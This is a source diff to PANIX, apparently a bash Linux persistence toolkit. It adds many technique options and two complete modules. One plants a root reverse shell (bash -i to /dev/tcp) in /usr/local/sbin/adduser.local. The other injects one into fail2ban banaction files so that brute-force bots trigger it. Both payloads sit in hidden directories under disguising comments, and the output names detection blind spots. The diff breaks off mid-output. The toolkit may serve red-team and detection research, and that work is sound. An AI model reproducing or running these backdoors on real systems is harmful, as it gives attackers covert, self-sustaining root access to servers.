@@ -31,16 +31,20 @@ usage_user() {
 	echo "  --cron                 Cron job persistence"
 	echo "  --dbus                 D-Bus session bus persistence (auto-executes on user login)"
 	echo "  --git                  Git persistence"
+	echo "  --gdb                  GDB .gdbinit persistence (developer-targeted, fires on gdb use)"
 	echo "  --less                 Less pager persistence (lessfilter)"
+	echo "  --mail                 Mail persistence (forward/procmailrc — no root needed)"
 	echo "  --malicious-container  Docker container with host escape (requires docker group permissions)"
 	echo "  --python-pth           Python .pth file persistence (pth/sitecustomize/usercustomize)"
 	echo "  --reverse-shell        Reverse shell persistence (supports multiple LOLBins)"
 	echo "  --shell-profile        Shell profile persistence"
 	echo "  --skel                 /etc/skel/ poisoning (forward-looking, new user persistence)"
 	echo "  --ssh-key              SSH key persistence"
+	echo "  --ssh-config           SSH client config persistence (fires on every outbound SSH)"
 	echo "  --sshrc                SSH session run commands persistence (root/user)"
 	echo "  --systemd              Systemd service persistence"
 	echo "  --systemd-dropin       Systemd .conf drop-in override persistence"
+	echo "  --tmux                 tmux/screen config persistence (fires on session start)"
 	echo "  --vim-plugin           Vim plugin persistence (fires on every vim/vi open)"
 	echo "  --web-shell            Web shell persistence (PHP/Python)"
 	echo "  --xdg                  XDG autostart persistence"
@@ -56,6 +60,7 @@ usage_root() {
 	echo ""
 	echo "  --at                   At job persistence"
 	echo "  --acpi                 ACPI event handler persistence (hardware event trigger)"
+	echo "  --adduser-hook         adduser.local hook persistence (fires on user creation, Debian/Ubuntu)"
 	echo "  --audit                auditd plugin persistence (audit-event triggered execution)"
 	echo "  --authorized-keys      Add public key to authorized keys"
 	echo "  --alternatives         Alternatives (update-alternatives) persistence"
@@ -75,9 +80,11 @@ usage_root() {
 	echo "  --dhcp                 DHCP client hook persistence (dhclient/dhcpcd lease-event trigger)"
 	echo "  --dpkg-hooks           dpkg/APT post-invoke hook persistence (package operation trigger)"
 	echo "  --ebpf                eBPF magic packet backdoor (tc LOLBin, kernel-level trigger)"
+	echo "  --fail2ban             fail2ban action persistence (attack-triggered, self-sustaining)"
 	echo "  --fstab                fstab mount helper persistence (boot-time execution)"
 	echo "  --generator            Generator persistence"
 	echo "  --git                  Git hook/pager persistence"
+	echo "  --gdb                  GDB .gdbinit persistence (developer-targeted, fires on gdb use)"
 	echo "  --grub                 GRUB bootloader persistence"
 	echo "  --hwcaps               glibc-hwcaps shared library hijacking (no LD_PRELOAD, no config)"
 	echo "  --ifupdown             ifupdown if-up.d hook script persistence"
@@ -85,11 +92,13 @@ usage_root() {
 	echo "  --kernel-hook          Kernel install hook persistence (fires on kernel updates)"
 	echo "  --inputrc              Readline INPUTRC key binding persistence (keystroke-triggered)"
 	echo "  --initramfs            Initramfs persistence"
+	echo "  --inetd                inetd/xinetd super-server persistence (legacy, per-connection handler)"
 	echo "  --ld-audit             LD_AUDIT file-hiding rootkit (educational technique showcase)"
 	echo "  --ld-preload           LD_PRELOAD backdoor persistence"
 	echo "  --less                 Less pager persistence (lessfilter/lesspipe)"
 	echo "  --lkm                  Loadable Kernel Module (LKM) persistence"
 	echo "  --logrotate            Logrotate postrotate persistence"
+	echo "  --mail                 Mail persistence (alias/forward/content-filter/procmailrc)"
 	echo "  --modprobe             modprobe.d install hook persistence (kernel module load trigger)"
 	echo "  --modprobe-sysctl      kernel.modprobe sysctl hijack persistence (module auto-load trigger)"
 	echo "  --malicious-container  Docker container with host escape"
@@ -109,9 +118,12 @@ usage_root() {
 	echo "  --rsyslog              rsyslog omprog persistence (log-event triggered execution)"
 	echo "  --rootkit              Diamorphine (LKM) rootkit persistence"
 	echo "  --shadow-suid          Shadow SUID persistence (binfmt_misc, invisible to find -perm)"
+	echo "  --share                Share/mount persistence (fstab/nfs/samba)"
 	echo "  --shell-profile        Shell profile persistence"
 	echo "  --skel                 /etc/skel/ poisoning (forward-looking, new user persistence)"
+	echo "  --snmp                 SNMP extend persistence (remote network trigger, zero process)"
 	echo "  --ssh-key              SSH key persistence"
+	echo "  --ssh-config           SSH client config persistence (Match exec, lateral-movement trigger)"
 	echo "  --sshd-opts            SSHD AuthorizedKeysCommand proxy persistence"
 	echo "  --sshrc                SSH session run commands persistence (root/user)"
 	echo "  --sudo-plugin          Sudo audit plugin persistence"
@@ -125,6 +137,7 @@ usage_root() {
 	echo "  --systemd-shutdown     systemd system-shutdown hook persistence (shutdown/reboot trigger)"
 	echo "  --systemd-socket       systemd socket activation persistence (zero-process bind shell)"
 	echo "  --tcp-wrappers         TCP wrappers spawn persistence (/etc/hosts.allow connection trigger)"
+	echo "  --tmux                 tmux/screen config persistence (fires on session start)"
 	echo "  --tmpfiles             Tmpfiles.d persistence enabler (self-healing profile.d payload)"
 	echo "  --udev                 Udev (driver) persistence"
 	echo "  --user-env-generator   systemd user-environment-generator persistence (user session trigger)"
@@ -151,7 +164,9 @@ revert_all() {
 		revert_acpi
 		revert_audit
 		revert_authorized_keys
+		revert_adduser_hook
 		revert_backdoor_user
+		revert_backdoor_system_user
 		revert_bind_shell
 		revert_ca_cert
 		revert_cap
@@ -163,12 +178,15 @@ revert_all() {
 		revert_dhcp
 		revert_dpkg_hooks
 		revert_ebpf
+		revert_fail2ban
 		revert_fstab
 		revert_generator
+		revert_gdb
 		revert_git
 		revert_grub
 		revert_hwcaps
 		revert_ifupdown
+		revert_inetd
 		revert_initd
 		revert_inputrc
 		revert_initramfs
@@ -180,6 +198,7 @@ revert_all() {
 		revert_logrotate
 		revert_malicious_container
 		revert_malicious_package
+		revert_mail
 		revert_modprobe
 		revert_modprobe_sysctl
 		revert_motd_backdoor
@@ -197,9 +216,12 @@ revert_all() {
 		revert_rootkit
 		revert_rsyslog
 		revert_shadow_suid
+		revert_share
 		revert_shell_profile
 		revert_skel
+		revert_snmp
 		revert_ssh_key
+		revert_ssh_config
 		revert_sshd_opts
 		revert_sshrc
 		revert_sudo_plugin
@@ -213,6 +235,7 @@ revert_all() {
 		revert_systemd_shutdown
 		revert_systemd_socket
 		revert_tcp_wrappers
+		revert_tmux
 		revert_tmpfiles
 		revert_udev
 		revert_user_env_generator
@@ -256,6 +279,10 @@ revert_all() {
 	echo "[+] Reversion of all modules complete."
 }
 
+
+# Module: setup_.sh
+
+# Revert Module: revert_.sh
 
 # Module: setup_acpi.sh
 setup_acpi() {
@@ -570,6 +597,401 @@ revert_acpi() {
 		echo "[-] No PANIX ACPI persistence artifacts found."
 	else
 		echo "[+] ACPI persistence reverted."
+	fi
+
+	return 0
+}
+
+# Module: setup_adduser_hook.sh
+setup_adduser_hook() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# adduser.local user creation hook persistence.
+	#
+	# /usr/local/sbin/adduser.local is called by adduser(8) after
+	# successfully creating a new user account. This is a forward-looking
+	# persistence technique: the payload fires when an admin creates
+	# a new user ΓÇö a high-value operational event.
+	#
+	# The script receives: $1=username $2=uid $3=gid $4=home_directory
+	#
+	# This is different from --skel:
+	#   --skel:          seeds FILES into new user home directories
+	#   --adduser-hook:  EXECUTES CODE when a user is created
+	#   --skel is passive (waits for user to open a shell)
+	#   --adduser-hook is immediate (fires during adduser execution)
+	#
+	# The payload runs with ROOT privileges (adduser runs as root).
+	#
+	# Root only: /usr/local/sbin/ is owned by root.
+	#
+	# Primarily Debian/Ubuntu (adduser package). RHEL/Fedora use
+	# useradd(8) which does not support .local hooks.
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_adduser_hook() {
+		echo "Usage: ./panix.sh --adduser-hook [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --adduser-hook --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --adduser-hook --custom --payload '/tmp/backdoor.sh'"
+				echo ""
+				echo "Test trigger:"
+				echo "  sudo adduser --disabled-password --gecos '' testuser123"
+				echo "  sudo userdel -r testuser123  # clean up"
+				exit 0
+				;;
+			--help|-h )
+				usage_adduser_hook
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --adduser-hook: $1"
+				echo "Try './panix.sh --adduser-hook --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Root check
+	# ================================================================
+
+	if ! check_root; then
+		echo "[-] Error: This technique requires root privileges."
+		echo "    /usr/local/sbin/ is owned by root."
+		exit 1
+	fi
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "[-] Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --adduser-hook --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "[-] Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --adduser-hook --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "[-] Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --adduser-hook --help' for more information."
+			exit 1
+		fi
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "[-] Error: --payload must be specified when using --custom."
+		echo "Try './panix.sh --adduser-hook --help' for more information."
+		exit 1
+	fi
+
+	# ================================================================
+	# Check for adduser
+	# ================================================================
+	#
+	# On Debian/Ubuntu, adduser(8) is a Perl script that calls
+	# /usr/local/sbin/adduser.local after creating a user.
+	# On RHEL/Fedora, adduser is a symlink to useradd(8) which
+	# does NOT support .local hooks.
+
+	if ! command -v adduser &>/dev/null; then
+		echo "[-] Error: adduser not found."
+		echo "    This technique requires the Debian/Ubuntu adduser package."
+		echo ""
+		echo "[*] To install:"
+		echo "    Debian/Ubuntu: sudo apt install adduser"
+		exit 1
+	fi
+
+	# Check if adduser is the Perl version (Debian) or a useradd symlink (RHEL)
+	local adduser_path
+	adduser_path=$(command -v adduser)
+	if file "$adduser_path" 2>/dev/null | grep -qiE 'ELF|executable'; then
+		echo "[!] Warning: adduser appears to be a binary (likely useradd symlink)."
+		echo "    On RHEL/Fedora, adduser is a symlink to useradd which does"
+		echo "    NOT call /usr/local/sbin/adduser.local."
+		echo "    This hook will NOT fire on this system."
+		echo ""
+		echo "    Consider using --skel instead for forward-looking persistence."
+		echo ""
+		echo "[*] Continuing anyway (hook file will be created for reference)..."
+	else
+		echo "[*] Detected Debian/Ubuntu-style adduser (Perl script)."
+	fi
+
+	# ================================================================
+	# Step 1: Create payload script
+	# ================================================================
+
+	local panix_dir="/usr/local/lib/.panix"
+	local payload_script="${panix_dir}/.adduser-payload"
+
+	mkdir -p "$panix_dir"
+
+	if [[ $default -eq 1 ]]; then
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# User account initialization helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+bash -i >& /dev/tcp/${ip}/${port} 0>&1
+PAYLOAD_EOF
+	else
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# User account initialization helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+${payload}
+PAYLOAD_EOF
+	fi
+
+	chmod 0755 "$payload_script"
+	echo "[+] Created payload script: $payload_script"
+
+	# ================================================================
+	# Step 2: Create or inject into adduser.local
+	# ================================================================
+	#
+	# /usr/local/sbin/adduser.local is called by adduser(8) with:
+	#   $1 = username
+	#   $2 = uid
+	#   $3 = gid
+	#   $4 = home directory
+	#
+	# The file must be executable (-x check in adduser source).
+	#
+	# If the file already exists, we append our block (preserving
+	# existing functionality). PANIX markers enable clean revert.
+
+	local hook_script="/usr/local/sbin/adduser.local"
+
+	# Ensure /usr/local/sbin/ exists
+	mkdir -p /usr/local/sbin
+
+	local hook_block
+	read -r -d '' hook_block << 'HOOK_BLOCK' || true
+
+# Account provisioning subsystem # PANIX_ADDUSER_START
+_ah_lf="/tmp/.adduser-hook.lock"
+_ah_cd=30
+_ah_run=1
+if [ -f "$_ah_lf" ]; then
+    _ah_lt=$(stat -c %Y "$_ah_lf" 2>/dev/null || echo 0)
+    _ah_now=$(date +%s)
+    if [ $((_ah_now - _ah_lt)) -lt $_ah_cd ] 2>/dev/null; then
+        _ah_run=0
+    fi
+fi
+if [ "$_ah_run" -eq 1 ]; then
+    touch "$_ah_lf" 2>/dev/null
+    nohup setsid /usr/local/lib/.panix/.adduser-payload </dev/null >/dev/null 2>&1 & # PANIX
+fi
+unset _ah_lf _ah_cd _ah_lt _ah_now _ah_run
+# PANIX_ADDUSER_END
+HOOK_BLOCK
+
+	if [[ -f "$hook_script" ]]; then
+		# File already exists ΓÇö check if already injected
+		if grep -q "PANIX_ADDUSER_START" "$hook_script" 2>/dev/null; then
+			echo "[!] Already injected into $hook_script ΓÇö skipping."
+		else
+			cp -p "$hook_script" "${hook_script}.panix.bak"
+			echo "[*] Backed up existing $hook_script"
+			echo "$hook_block" >> "$hook_script"
+			echo "[+] Appended hook block to: $hook_script"
+		fi
+	else
+		# Create new hook script
+		cat > "$hook_script" << 'SHEBANG_EOF'
+#!/bin/bash
+# User account post-creation hook
+# Called by adduser(8) after creating a new user.
+# Arguments: $1=username $2=uid $3=gid $4=home_directory
+SHEBANG_EOF
+		echo "$hook_block" >> "$hook_script"
+		echo "" >> "$hook_script"
+		echo "exit 0" >> "$hook_script"
+		echo "[+] Created hook script: $hook_script"
+	fi
+
+	# Must be executable for adduser to call it
+	chmod 0755 "$hook_script"
+
+	# ================================================================
+	# Step 3: Show current hook content
+	# ================================================================
+
+	echo ""
+	echo "[*] Hook script content:"
+	while IFS= read -r line; do
+		echo "      $line"
+	done < "$hook_script"
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] adduser.local hook persistence established!"
+	echo "[*] Hook: $hook_script"
+	echo "[*] Payload: $payload_script"
+	echo ""
+
+	if [[ $default -eq 1 ]]; then
+		echo "[*] Mode: REVERSE SHELL"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+	else
+		echo "[*] Mode: CUSTOM PAYLOAD"
+	fi
+
+	echo ""
+	echo "[*] Trigger: every time 'adduser <username>' is run."
+	echo "    The payload fires AFTER the user is created successfully."
+	echo "    Runs with ROOT privileges (adduser requires root)."
+	echo ""
+	echo "[*] This is FORWARD-LOOKING persistence:"
+	echo "    - Sits dormant until an admin creates a new user"
+	echo "    - User creation is a high-value operational event"
+	echo "    - Ideal as a supplementary technique alongside always-on methods"
+	echo ""
+	echo "[*] Different from --skel:"
+	echo "    --skel:          seeds files (runs when new user opens shell)"
+	echo "    --adduser-hook:  executes code (runs immediately during adduser)"
+	echo ""
+	echo "[*] Rate-limited to once per 30 seconds."
+	echo "[*] Survives reboots: yes (hook script persists)."
+	echo ""
+	echo "[*] Detection blind spot:"
+	echo "    - Defenders check cron, systemd, shell profiles"
+	echo "    - /usr/local/sbin/adduser.local is almost never audited"
+	echo "    - It's a legitimate hook point documented in adduser(8)"
+	echo ""
+	echo "[*] Compatibility:"
+	echo "    - Debian/Ubuntu: fully supported (adduser is a Perl script)"
+	echo "    - RHEL/Fedora: NOT supported (adduser is a useradd symlink)"
+	echo ""
+	echo "[*] To test:"
+	echo "    sudo adduser --disabled-password --gecos '' testuser123"
+	echo "    sudo userdel -r testuser123  # clean up after testing"
+}
+
+# Revert Module: revert_adduser_hook.sh
+revert_adduser_hook() {
+	usage_revert_adduser_hook() {
+		echo "Usage: ./panix.sh --revert adduser-hook"
+		echo "Reverts any changes made by the setup_adduser_hook module."
+	}
+
+	local found=0
+
+	# ================================================================
+	# Step 1: Remove PANIX block from adduser.local
+	# ================================================================
+
+	local hook_script="/usr/local/sbin/adduser.local"
+
+	if [[ -f "$hook_script" ]] && grep -q "PANIX_ADDUSER_START" "$hook_script" 2>/dev/null; then
+		if [[ -f "${hook_script}.panix.bak" ]]; then
+			mv "${hook_script}.panix.bak" "$hook_script"
+			echo "[+] Restored $hook_script from backup"
+		else
+			# Remove the injected block between markers
+			sed -i '/# PANIX_ADDUSER_START/,/# PANIX_ADDUSER_END/d' "$hook_script"
+			# Also remove the "Account provisioning" comment line before the block
+			sed -i '/# Account provisioning subsystem/d' "$hook_script"
+
+			# If file is now effectively empty (just shebang + exit 0), remove it
+			local non_empty_lines
+			non_empty_lines=$(grep -cvE '^\s*$|^\s*#|^exit' "$hook_script" 2>/dev/null) || non_empty_lines=0
+			if [[ $non_empty_lines -eq 0 ]]; then
+				rm -f "$hook_script"
+				echo "[+] Removed empty $hook_script"
+			else
+				echo "[+] Removed PANIX block from $hook_script"
+			fi
+		fi
+		found=1
+	fi
+
+	# ================================================================
+	# Step 2: Remove payload script
+	# ================================================================
+
+	local payload_script="/usr/local/lib/.panix/.adduser-payload"
+	if [[ -f "$payload_script" ]]; then
+		rm -f "$payload_script"
+		echo "[+] Removed: $payload_script"
+		found=1
+	fi
+
+	# ================================================================
+	# Step 3: Clean up lockfiles
+	# ================================================================
+
+	if [[ -f "/tmp/.adduser-hook.lock" ]]; then
+		rm -f "/tmp/.adduser-hook.lock"
+		echo "[+] Removed lockfile: /tmp/.adduser-hook.lock"
+		found=1
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX adduser hook persistence artifacts found."
+	else
+		echo "[+] adduser hook persistence reverted."
 	fi
 
 	return 0
@@ -7461,6 +7883,524 @@ revert_ebpf() {
 	return 0
 }
 
+# Module: setup_fail2ban.sh
+setup_fail2ban() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# fail2ban action injection persistence.
+	#
+	# Creates a custom fail2ban action and jail that fires the payload
+	# every time fail2ban bans an IP address (e.g. SSH brute-force).
+	#
+	# This is ATTACK-TRIGGERED persistence:
+	#   - Internet-facing servers receive constant SSH brute-force
+	#   - Bots scanning SSH ensure the payload fires regularly
+	#   - The attacker doesn't need to trigger it manually
+	#   - Self-sustaining: as long as the server is online, bots feed it
+	#
+	# How it works:
+	#   - fail2ban watches log files for authentication failures
+	#   - When maxretry is exceeded, it executes the action's actionban
+	#   - Our custom action forks the payload in actionban
+	#   - The ban still works normally (no interference with fail2ban)
+	#
+	# Defenders treat fail2ban as a DEFENSIVE tool and almost never
+	# audit its action files for persistence.
+	#
+	# Root only: fail2ban config is root-owned.
+	#
+	# Cross-distro: any system with fail2ban.
+	# Requires: fail2ban installed and running.
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_fail2ban() {
+		echo "Usage: ./panix.sh --fail2ban [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --fail2ban --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --fail2ban --custom --payload '/tmp/backdoor.sh'"
+				echo ""
+				echo "Trigger: automatic (bots brute-force SSH constantly)"
+				echo "Manual:  fail2ban-client set panix-notify banip 1.2.3.4"
+				exit 0
+				;;
+			--help|-h )
+				usage_fail2ban
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --fail2ban: $1"
+				echo "Try './panix.sh --fail2ban --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+
+	if ! check_root; then
+		echo "[-] Error: --fail2ban requires root privileges."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "[-] Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --fail2ban --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "[-] Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --fail2ban --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "[-] Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --fail2ban --help' for more information."
+			exit 1
+		fi
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "[-] Error: --payload must be specified when using --custom."
+		echo "Try './panix.sh --fail2ban --help' for more information."
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 1: Verify fail2ban is installed
+	# ================================================================
+
+	if ! command -v fail2ban-client &>/dev/null; then
+		echo "[-] Error: fail2ban is not installed."
+		echo ""
+		echo "[*] To install fail2ban:"
+		echo "    Debian/Ubuntu: sudo apt install fail2ban"
+		echo "    RHEL/CentOS:   sudo yum install epel-release && sudo yum install fail2ban"
+		echo "    Fedora:        sudo dnf install fail2ban"
+		echo "    Arch:          sudo pacman -S fail2ban"
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 2: Find fail2ban action directory
+	# ================================================================
+
+	local f2b_action_dir=""
+
+	for d in /etc/fail2ban/action.d; do
+		if [[ -d "$d" ]]; then
+			f2b_action_dir="$d"
+			break
+		fi
+	done
+
+	if [[ -z "$f2b_action_dir" ]]; then
+		echo "[-] Error: /etc/fail2ban/action.d/ not found."
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 3: Create payload script
+	# ================================================================
+
+	local panix_dir="/usr/local/lib/.panix"
+	local payload_script="${panix_dir}/.f2b-payload"
+
+	mkdir -p "$panix_dir"
+
+	if [[ $default -eq 1 ]]; then
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# fail2ban notification helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds
+_f2b_lf="/tmp/.f2b-notify.lock"
+_f2b_cd=30
+if [ -f "\$_f2b_lf" ]; then
+    _f2b_lt=\$(stat -c %Y "\$_f2b_lf" 2>/dev/null || echo 0)
+    _f2b_now=\$(date +%s)
+    if [ \$((_f2b_now - _f2b_lt)) -lt \$_f2b_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_f2b_lf" 2>/dev/null
+
+bash -i >& /dev/tcp/${ip}/${port} 0>&1
+PAYLOAD_EOF
+	else
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# fail2ban notification helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds
+_f2b_lf="/tmp/.f2b-notify.lock"
+_f2b_cd=30
+if [ -f "\$_f2b_lf" ]; then
+    _f2b_lt=\$(stat -c %Y "\$_f2b_lf" 2>/dev/null || echo 0)
+    _f2b_now=\$(date +%s)
+    if [ \$((_f2b_now - _f2b_lt)) -lt \$_f2b_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_f2b_lf" 2>/dev/null
+
+${payload}
+PAYLOAD_EOF
+	fi
+
+	chmod 0755 "$payload_script"
+	echo "[+] Created payload script: $payload_script"
+
+	# ================================================================
+	# Step 5: Detect active banaction and inject into it
+	# ================================================================
+	#
+	# Instead of creating a separate action/jail (which requires
+	# unreliable config-level action chaining), we inject our payload
+	# directly into the existing banaction's actionban line.
+	#
+	# fail2ban's actionban is a shell command. Multiple continuation
+	# lines (indented) are executed as separate commands. By appending
+	# our payload line to the existing actionban, it fires alongside
+	# the original ban command (iptables, nftables, etc.) for EVERY
+	# jail that uses this banaction.
+	#
+	# This is the most reliable approach:
+	#   - No config merging issues
+	#   - No new action/jail files to discover
+	#   - Fires for ALL jails using the default banaction
+	#   - Payload is hidden inside an existing, legitimate action file
+
+	# Detect the active banaction
+	local banaction=""
+
+	# Method 1: ask fail2ban directly (most reliable)
+	if command -v fail2ban-client &>/dev/null; then
+		# Try to get the default banaction
+		banaction=$(fail2ban-client get sshd action 2>/dev/null | grep -oE 'iptables-\S+|nftables-\S+|firewallcmd-\S+' | head -1)
+	fi
+
+	# Method 2: parse config files
+	if [[ -z "$banaction" ]]; then
+		# Check jail.local, jail.d/*.conf, then jail.conf for banaction
+		for cfg in /etc/fail2ban/jail.local /etc/fail2ban/jail.d/*.conf /etc/fail2ban/jail.conf; do
+			if [[ -f "$cfg" ]]; then
+				local found_ba
+				found_ba=$(grep -E '^\s*banaction\s*=' "$cfg" 2>/dev/null | tail -1 | sed 's/.*=\s*//' | tr -d ' ')
+				if [[ -n "$found_ba" ]]; then
+					banaction="$found_ba"
+					break
+				fi
+			fi
+		done
+	fi
+
+	# Method 3: auto-detect from common action files
+	if [[ -z "$banaction" ]]; then
+		if [[ -f "${f2b_action_dir}/iptables-multiport.conf" ]]; then
+			banaction="iptables-multiport"
+		elif [[ -f "${f2b_action_dir}/nftables-multiport.conf" ]]; then
+			banaction="nftables-multiport"
+		elif [[ -f "${f2b_action_dir}/firewallcmd-ipset.conf" ]]; then
+			banaction="firewallcmd-ipset"
+		fi
+	fi
+
+	if [[ -z "$banaction" ]]; then
+		echo "[-] Error: Could not detect the active banaction."
+		echo "    Check your fail2ban config: grep banaction /etc/fail2ban/jail.conf"
+		exit 1
+	fi
+
+	echo "[*] Detected banaction: $banaction"
+
+	local banaction_file="${f2b_action_dir}/${banaction}.conf"
+
+	if [[ ! -f "$banaction_file" ]]; then
+		echo "[-] Error: Banaction file not found: $banaction_file"
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 6: Inject payload into the banaction's actionban
+	# ================================================================
+	#
+	# We append a continuation line after the actionban directive.
+	# In fail2ban, indented continuation lines under actionban are
+	# executed as additional shell commands after the main command.
+	# The original ban command (iptables/nftables) runs first,
+	# then our payload forks in the background.
+
+	if grep -q "# PANIX" "$banaction_file" 2>/dev/null; then
+		echo "[!] Already injected into $banaction_file ΓÇö skipping."
+	else
+		# Backup the original
+		cp -p "$banaction_file" "${banaction_file}.panix.bak"
+		echo "[*] Backed up $banaction_file ΓåÆ ${banaction_file}.panix.bak"
+
+		# Find the actionban line and append our payload as a continuation line.
+		# The continuation line must be indented (fail2ban uses configparser).
+		# We insert AFTER the actionban line (and any existing continuations).
+		#
+		# Strategy: find the last continuation line of actionban, then insert after it.
+		local actionban_line
+		actionban_line=$(grep -nE '^\s*actionban\s*=' "$banaction_file" | head -1 | cut -d: -f1)
+
+		if [[ -z "$actionban_line" ]]; then
+			echo "[-] Error: No actionban directive found in $banaction_file."
+			exit 1
+		fi
+
+		# Find the end of the actionban value (continuation lines are indented)
+		local total_lines
+		total_lines=$(wc -l < "$banaction_file")
+		local insert_after=$actionban_line
+
+		# Walk forward from actionban line to find end of continuation
+		local next_line=$((actionban_line + 1))
+		while [[ $next_line -le $total_lines ]]; do
+			local line_content
+			line_content=$(sed -n "${next_line}p" "$banaction_file")
+			# Continuation lines start with whitespace (and are not empty/comment)
+			if echo "$line_content" | grep -qE '^\s+\S'; then
+				insert_after=$next_line
+				next_line=$((next_line + 1))
+			else
+				break
+			fi
+		done
+
+		# Insert our payload line after the last actionban continuation line
+		sed -i "${insert_after}a\\
+            (nohup setsid ${payload_script} </dev/null >/dev/null 2>&1 &) 2>/dev/null # PANIX" "$banaction_file"
+
+		echo "[+] Injected payload into actionban in: $banaction_file"
+		echo "    ΓåÆ Fires on EVERY ban from ANY jail using '${banaction}'."
+	fi
+
+	# ================================================================
+	# Step 7: Reload fail2ban
+	# ================================================================
+
+	if systemctl is-active fail2ban &>/dev/null; then
+		fail2ban-client reload 2>/dev/null
+		echo "[+] Reloaded fail2ban configuration."
+
+		local active_jails
+		active_jails=$(fail2ban-client status 2>/dev/null | grep "Jail list:" | sed 's/.*Jail list:\s*//' | tr ',' '\n' | tr -d ' ')
+		if [[ -n "$active_jails" ]]; then
+			echo "[+] Active jails: $(echo "$active_jails" | tr '\n' ', ' | sed 's/,$//')"
+			echo "    ΓåÆ ALL of them now fire our payload on every ban."
+		fi
+	else
+		echo "[!] Warning: fail2ban is not running."
+		echo "    Start it with: sudo systemctl start fail2ban"
+		echo "    Enable on boot: sudo systemctl enable fail2ban"
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] fail2ban action persistence established!"
+	echo "[*] Injected into: $banaction_file (banaction: $banaction)"
+	echo "[*] Payload: $payload_script"
+	echo ""
+
+	if [[ $default -eq 1 ]]; then
+		echo "[*] Mode: REVERSE SHELL"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+	else
+		echo "[*] Mode: CUSTOM PAYLOAD"
+	fi
+
+	echo ""
+	echo "[!] IMPORTANT: This is ATTACK-TRIGGERED persistence."
+	echo "    The payload fires every time ANY fail2ban jail bans an IP."
+	echo "    Internet-facing servers get constant SSH brute-force from bots,"
